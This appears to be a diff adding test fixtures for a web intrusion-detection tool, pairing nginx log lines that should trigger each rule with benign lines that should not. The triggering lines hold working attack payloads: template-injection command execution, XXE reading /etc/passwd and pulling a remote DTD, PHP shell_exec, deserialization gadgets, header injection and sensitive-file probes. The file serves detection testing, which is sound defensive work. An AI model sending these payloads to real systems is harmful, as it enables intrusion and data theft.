@@ -1,0 +1,178 @@
+# The web rules for template injection, XXE, NoSQL injection, PHP code,
+# deserialization, open redirects, CR/LF injection, sensitive files and
+# known-exploit probes, from nginx access-log lines. (What only the inline
+# check sees - cookies, headers, bodies - is in tests/test_web_depth.cpp.)
+
+- rule: HTTP_SSTI
+  parser: nginx-access
+  fires:
+    - name: Jinja2 reaching Python's object graph
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /hello?name=%7B%7B%27%27.__class__.__mro__%5B1%5D.__subclasses__()%7D%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+    - name: Spring expression running a command
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /page?lang=$%7BT(java.lang.Runtime).getRuntime().exec(%27id%27)%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+    - name: Struts OGNL in the path
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /%24%7B%28%23_memberAccess%5B%27allowStaticMethodAccess%27%5D%3Dtrue%29%7D/index.action HTTP/1.1" 404 0 "-" "Mozilla/5.0"'
+    - name: two arithmetic probes (a template-injection scan)
+      ip: 203.0.113.9
+      lines:
+        - '203.0.113.9 - - [{nginx}] "GET /hello?name=%7B%7B7*7%7D%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+        - '203.0.113.9 - - [{nginx}] "GET /hello?name=$%7B7*7%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+  quiet:
+    - name: one arithmetic probe
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /hello?name=%7B%7B7*7%7D%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+    - name: a template placeholder in text
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /mail?template=Hello%20%7B%7B%20name%20%7D%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+
+- rule: HTTP_XXE
+  parser: nginx-access
+  fires:
+    - name: an external entity reading /etc/passwd
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /import?xml=%3C!DOCTYPE%20x%20%5B%3C!ENTITY%20xxe%20SYSTEM%20%22file:///etc/passwd%22%3E%5D%3E%3Cx%3E%26xxe;%3C/x%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+    - name: a parameter entity fetching a remote DTD
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /import?xml=%3C!DOCTYPE%20x%20%5B%3C!ENTITY%20%25%20r%20SYSTEM%20%22http://198.51.100.7/e.dtd%22%3E%25r;%5D%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+  quiet:
+    - name: a document with a plain DOCTYPE
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /import?xml=%3C!DOCTYPE%20html%3E%3Cp%3Ehi%3C/p%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+
+- rule: HTTP_NOSQLI
+  parser: nginx-access
+  fires:
+    - name: logging in with password[$ne]
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /login?user=admin&password%5B%24ne%5D=x HTTP/1.1" 302 0 "-" "Mozilla/5.0"'
+    - name: a $where that always holds
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /users?name=a%27;%20return%20true;%20var%20b=%27 HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+  quiet:
+    - name: a bracketed filter that isn't an operator
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /shop?price%5Bmin%5D=10&price%5Bmax%5D=50 HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+    - name: a price in dollars
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /shop?label=%245%20off HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+
+- rule: HTTP_PHP_INJECTION
+  parser: nginx-access
+  fires:
+    - name: system() in a value
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /ping?host=x;system(%27id%27); HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+    - name: a PHP opening tag
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /page?lang=%3C?php%20echo%20shell_exec($_GET%5B%27c%27%5D);%20?%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+    - name: complex-syntax code
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /page?x=$%7B@print(md5(31337))%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+  quiet:
+    - name: a search for how to use system()
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /search?q=php%20system()%20example HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+    - name: a sort order with brackets
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /list?sort=name(asc) HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+
+- rule: HTTP_DESERIALIZATION
+  parser: nginx-access
+  fires:
+    - name: a Java object naming a commons-collections gadget
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /invoke?data=rO0ABXNyADpvcmcuYXBhY2hlLmNvbW1vbnMuY29sbGVjdGlvbnMuZnVuY3RvcnMuSW52b2tlclRyYW5zZm9ybWVy HTTP/1.1" 500 0 "-" "Mozilla/5.0"'
+    - name: a PHP object
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /cart?state=O:8:%22Shipping%22:1:%7Bs:4:%22file%22;s:11:%22/etc/passwd%22;%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+    - name: a YAML tag that builds a Python object
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /config?yaml=!!python/object/apply:os.system%20%5B%22id%22%5D HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+  quiet:
+    - name: one Java object without a gadget (old frameworks keep state so)
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /view?state=rO0ABXNyABNqYXZhLnV0aWwuQXJyYXlMaXN0 HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+    - name: a PHP array (not an object)
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /cart?items=a:1:%7Bi:0;s:3:%22abc%22;%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+
+- rule: HTTP_OPEN_REDIRECT
+  parser: nginx-access
+  fires:
+    - name: a backslash trick
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /login?next=/%5Cevil.example/ HTTP/1.1" 302 0 "-" "Mozilla/5.0"'
+    - name: an at-sign trick
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /out?url=https://shop.example@evil.example/ HTTP/1.1" 302 0 "-" "Mozilla/5.0"'
+  quiet:
+    - name: a redirect within the site
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /login?next=/account/orders HTTP/1.1" 302 0 "-" "Mozilla/5.0"'
+    - name: a plain link to another site
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /out?url=https://partner.example/offer HTTP/1.1" 302 0 "-" "Mozilla/5.0"'
+
+- rule: HTTP_SMUGGLING
+  parser: nginx-access
+  fires:
+    - name: a Set-Cookie header injected through a value
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /lang?l=en%0d%0aSet-Cookie:%20admin=1 HTTP/1.1" 302 0 "-" "Mozilla/5.0"'
+    - name: a second request in the path
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /a%0d%0aGET%20/admin%20HTTP/1.1 HTTP/1.1" 400 0 "-" "Mozilla/5.0"'
+  quiet:
+    - name: line breaks in a message
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /send?msg=Hello%0d%0aNote:%20see%20you HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+
+- rule: HTTP_SENSITIVE_FILE
+  parser: nginx-access
+  fires:
+    - name: the git config
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /.git/config HTTP/1.1" 404 0 "-" "Mozilla/5.0"'
+    - name: an .env file, encoded
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /app/%2eenv HTTP/1.1" 404 0 "-" "Mozilla/5.0"'
+    - name: two backup or config files
+      ip: 203.0.113.9
+      lines:
+        - '203.0.113.9 - - [{nginx}] "GET /config.php.bak HTTP/1.1" 404 0 "-" "Mozilla/5.0"'
+        - '203.0.113.9 - - [{nginx}] "GET /wp-config.php~ HTTP/1.1" 404 0 "-" "Mozilla/5.0"'
+  quiet:
+    - name: certificate renewal
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /.well-known/acme-challenge/a1b2c3 HTTP/1.1" 200 64 "-" "Mozilla/5.0"'
+    - name: a blog post about .env files
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /blog/.env-tips HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+    - name: one config file a single-page app loads
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /config.json HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+    - name: a crawler fetching two real config.xml downloads (seen in real traffic)
+      ip: 66.249.73.135
+      lines:
+        - '66.249.73.135 - - [{nginx}] "GET /files/logstash/config.xml HTTP/1.1" 200 3304 "-" "Mozilla/5.0 (compatible; Googlebot/2.1)"'
+        - '66.249.73.135 - - [{nginx}] "GET /projects/securitrack/config.xml HTTP/1.1" 301 353 "-" "Mozilla/5.0 (compatible; Googlebot/2.1)"'
+
+- rule: HTTP_EXPLOIT_PROBE
+  parser: nginx-access
+  fires:
+    - name: two exploit paths for software that isn't here
+      ip: 203.0.113.9
+      lines:
+        - '203.0.113.9 - - [{nginx}] "GET /vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php HTTP/1.1" 404 0 "-" "Mozilla/5.0"'
+        - '203.0.113.9 - - [{nginx}] "GET /api/timelion/run HTTP/1.1" 404 0 "-" "Mozilla/5.0"'
+  quiet:
+    - name: one
+      ip: 203.0.113.9
+      line: '203.0.113.9 - - [{nginx}] "GET /api/timelion/run HTTP/1.1" 404 0 "-" "Mozilla/5.0"'
+    - name: the software is here (answered 200), its own users
+      ip: 203.0.113.9
+      repeat: 5
+      line: '203.0.113.9 - - [{nginx}] "GET /api/timelion/run HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
